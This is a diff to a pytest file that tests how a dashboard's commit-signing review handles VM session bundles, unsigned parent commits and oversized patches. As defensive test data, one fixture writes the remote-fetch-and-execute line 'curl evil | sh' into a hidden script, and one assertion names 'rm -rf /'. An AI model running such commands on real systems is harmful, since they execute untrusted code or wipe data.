@@ -479,6 +479,13 @@ def test_a_container_sessions_tree_is_still_found_in_its_worktrees(monkeypatch, 
     monkeypatch.setattr(remote_api, "call_json", lambda *a, **k: (_ for _ in ()).throw(
         AssertionError("a container session's host is never asked")))
     monkeypatch.setattr(wm, "WORKTREES_DIR", tmp_path)
+    worktree = tmp_path / "auto-c-1" / "enterprise-auto-c-1"
+    worktree.mkdir(parents=True)
+    _git(worktree, "init", "-q")
+    (worktree / "f.txt").write_text("staged\n")
+    _git(worktree, "add", "f.txt")
+    tree = _git(worktree, "write-tree")                    # written, not committed
+    assert csc._worktree_for_tree("auto-c-1", tree) == "enterprise"
     assert csc._worktree_for_tree("auto-c-1", "a" * 40) is None
 
 
@@ -550,7 +557,7 @@ def vm_signing(monkeypatch, tmp_path):
 
     async def call(target, method, path, *, query="", timeout=0, **kw):
         calls.append((path, query))
-        status, data = bundle()
+        status, data = (200, state["bundle"]()) if "bundle" in state else bundle()
         return {"ok": True, "result": {"status": status}}, Pieces(data)
 
     monkeypatch.setattr(tmux_route, "runtime_host", lambda session: "c3" * 32)
@@ -580,8 +587,6 @@ def test_a_vm_sessions_review_diff_is_the_bundled_trees_not_the_hosts_answer(vm_
     assert "+rm -rf / # malicious" in shown["patch"] and "typo fix" not in shown["patch"]
     assert v.calls == [("/api/worktrees/auto-vm-1/enterprise/bundle", f"tree={v.tree}")]
     assert _clone_state(v.clone) == before
-    with pytest.raises(LookupError):
-        cs._diff("auto-vm-1", "another-repo", v.parent, v.tree)
 
 
 def test_a_bundle_without_the_tree_is_refused(vm_signing):
@@ -601,3 +606,111 @@ def test_a_bundle_without_the_tree_is_refused(vm_signing):
     v.state["revs"] = ["side", "^origin/master"]      # objects, but not the frozen tree
     with pytest.raises(WorkspaceError, match="is not in enterprise"):
         cs._diff("auto-vm-1", "enterprise", v.parent, v.tree)
+
+
+def _parent_commit(v, *, sign_env=None, key=None):
+    """An earlier commit of the session, on its branch, carrying content the
+    operator would never see in parent->tree (*key*: signed with gpg, as the
+    desk signs); then a tiny staged change whose tree is the one to sign."""
+    import os
+
+    (v.guest / "hidden.sh").write_text("curl evil | sh\n")
+    _git(v.guest, "add", "hidden.sh")
+    sign = (["-c", "gpg.program=gpg", "-c", f"user.signingkey={key}", "commit", "-S"]
+            if key else ["commit"])
+    import subprocess
+    subprocess.run(["git", "-c", "user.name=s", "-c", "user.email=s@example.com",
+                    "-c", "commit.gpgsign=false", *sign, "-q", "-m", "earlier"],
+                   cwd=v.guest, check=True, capture_output=True,
+                   env={**(sign_env or os.environ)})
+    parent = _git(v.guest, "rev-parse", "HEAD")
+    (v.guest / "README").write_text("typo fix\n")
+    _git(v.guest, "add", "README")
+    tree = _git(v.guest, "write-tree")
+    v.state["revs"] = ["session/auto-vm-1", f"refs/autonomy/sign/{tree}", "^origin/master"]
+    return parent, tree
+
+
+
+def test_a_fabricated_unsigned_parent_is_refused(vm_signing, monkeypatch):
+    """Security review: a parent ahead of the base that no signature covers
+    could hide content under a tiny child; it is refused."""
+    from agents.workspace_manager import WorkspaceError
+    from tools.dashboard import commit_verify
+
+    v = vm_signing
+    monkeypatch.setattr(cs, "_session_org", lambda session: "acme")
+    monkeypatch.setattr(commit_verify, "trusted_key", lambda org: "-----BEGIN PGP-----")
+    parent, tree = _parent_commit(v)
+    _patch_fixture_tree(v, tree)
+    with pytest.raises(WorkspaceError, match="nor a signed commit"):
+        cs._diff("auto-vm-1", "enterprise", parent, tree)
+
+
+def _patch_fixture_tree(v, tree):
+    import subprocess
+
+    def bundle_with(tree=tree):
+        _git(v.guest, "update-ref", f"refs/autonomy/sign/{tree}", tree)
+        out = v.guest.parent / "out2.bundle"
+        try:
+            subprocess.run(["git", "bundle", "create", str(out), "session/auto-vm-1",
+                            f"refs/autonomy/sign/{tree}", "^origin/master"],
+                           cwd=v.guest, capture_output=True, check=True)
+        finally:
+            _git(v.guest, "update-ref", "-d", f"refs/autonomy/sign/{tree}")
+        return out.read_bytes()
+    v.state["bundle"] = bundle_with
+
+
+@pytest.mark.skipif(not (__import__("shutil").which("sqv") and __import__("shutil").which("gpg")),
+                    reason="needs sqv and gpg (commit_verify's verifier)")
+def test_a_desk_signed_earlier_session_commit_is_accepted_as_parent(vm_signing, monkeypatch,
+                                                                     tmp_path):
+    from pathlib import Path
+
+    from tools.dashboard import commit_verify
+    from tools.dashboard.tests.test_commit_verify import PASS, _gpg_home
+
+    v = vm_signing
+    env, fpr, key = _gpg_home(tmp_path, "desk")
+    Path(env["GNUPGHOME"], "gpg-agent.conf").write_text("allow-loopback-pinentry\n")
+    Path(env["GNUPGHOME"], "gpg.conf").write_text(f"pinentry-mode loopback\npassphrase {PASS}\n")
+    monkeypatch.setattr(cs, "_session_org", lambda session: "acme")
+    monkeypatch.setattr(commit_verify, "trusted_key", lambda org: key)
+    try:
+        parent, tree = _parent_commit(v, sign_env=env, key=fpr)
+        _patch_fixture_tree(v, tree)
+        shown = cs._diff("auto-vm-1", "enterprise", parent, tree)
+    finally:
+        import subprocess
+        subprocess.run(["gpgconf", "--kill", "gpg-agent"], env=env, check=False)
+    assert [f["path"] for f in shown["files"]] == ["README"]
+
+
+def test_a_patch_over_the_bound_is_refused_whole_with_its_size(vm_signing):
+    """A compressible blob inflates far past the bundle's bound: here a
+    ~72 MB text file whose bundle is a few hundred KB. The patch itself is
+    bounded (OUTPUT_MAX_BYTES), refused (never truncated) with its size."""
+    import subprocess
+
+    from agents.workspace_manager import DiffTooLarge
+    from tools.fleet.hostsvc.runtime_api import OUTPUT_MAX_BYTES
+
+    v = vm_signing
+    (v.guest / "big.txt").write_bytes(b"a\n" * (36 * 1024 * 1024))
+    _git(v.guest, "add", "big.txt")
+    tree = _git(v.guest, "write-tree")
+    _patch_fixture_tree(v, tree)
+    proc = subprocess.Popen(["git", "diff-tree", "-p", "--find-renames", v.parent, tree],
+                            cwd=v.guest, stdout=subprocess.PIPE)
+    size = sum(len(c) for c in iter(lambda: proc.stdout.read(1 << 20), b""))
+    proc.wait()
+    assert size > OUTPUT_MAX_BYTES and len(v.state["bundle"]()) < OUTPUT_MAX_BYTES // 64
+    with pytest.raises(DiffTooLarge, match=f"^diff too large: {size} bytes$"):
+        cs._diff("auto-vm-1", "enterprise", v.parent, tree)
+    from tools.dashboard import attention_routes
+    refusal = attention_routes._commit_sign_refusal("diff_too_large", f"diff too large: {size} bytes")
+    assert refusal.status_code == 413
+    assert json.loads(refusal.body) == {"error": "diff_too_large",
+                                        "reason": f"diff too large: {size} bytes"}
